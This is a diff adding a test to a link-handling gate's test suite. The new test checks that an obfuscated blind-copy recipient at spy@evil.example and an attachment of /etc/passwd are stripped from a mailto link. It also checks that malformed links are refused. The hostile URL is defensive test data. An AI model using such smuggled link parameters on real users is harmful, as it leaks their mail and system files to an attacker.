@@ -76,6 +76,17 @@ describe('AppLinkGate', (): void => {
     expect(launcher.opened).toEqual([]);
   });
 
+  it('never lets a page add a blind copy, and refuses an email link it can’t read', async (): Promise<void> => {
+    activations.record(page);
+    const url: string = 'mailto:ada@example.com?%62cc=spy@evil.example&subject=Hi&attach=/etc/passwd';
+    await gate.handle({ contentsId: page, frameUrl: site, url });
+    expect(prompter.composed).toEqual(['mailto:ada@example.com?subject=Hi']);
+
+    activations.record(page);
+    await gate.handle({ contentsId: page, frameUrl: site, url: 'mailto:ada@example.com?subject=%' });
+    expect(prompter.composed).toHaveLength(1);
+  });
+
   it('asks once, naming the site and the app, then opens the link in the app', async (): Promise<void> => {
     activations.record(page);
     await gate.handle({ contentsId: page, frameUrl: `${site}/j/1`, url: 'zoommtg://zoom.us/join?confno=1' });
